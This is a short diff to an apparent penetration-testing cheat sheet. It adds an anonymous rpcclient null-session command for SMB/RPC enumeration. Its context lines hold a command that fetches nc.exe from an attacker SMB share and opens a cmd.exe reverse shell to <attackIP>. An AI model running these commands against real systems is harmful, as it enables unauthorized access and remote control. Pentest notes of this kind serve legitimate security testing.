@@ -53,6 +53,12 @@ python /some/path/impacket/examples/smbserver.py share .
 copy \\<attackIP>\share\nc.exe C:\nc.exe;C:\nc.exe <attackIP> <PORT> -e cmd.exe
 ```
 
+### Connect to RPC - TCP 445
+```bash
+rpcclient -U "" -N <IP> #No creds
+```
+https://book.hacktricks.xyz/pentesting/pentesting-smb#obtain-information
+
 ### enum4linux
 https://github.com/CiscoCXSecurity/enum4linux
 ```
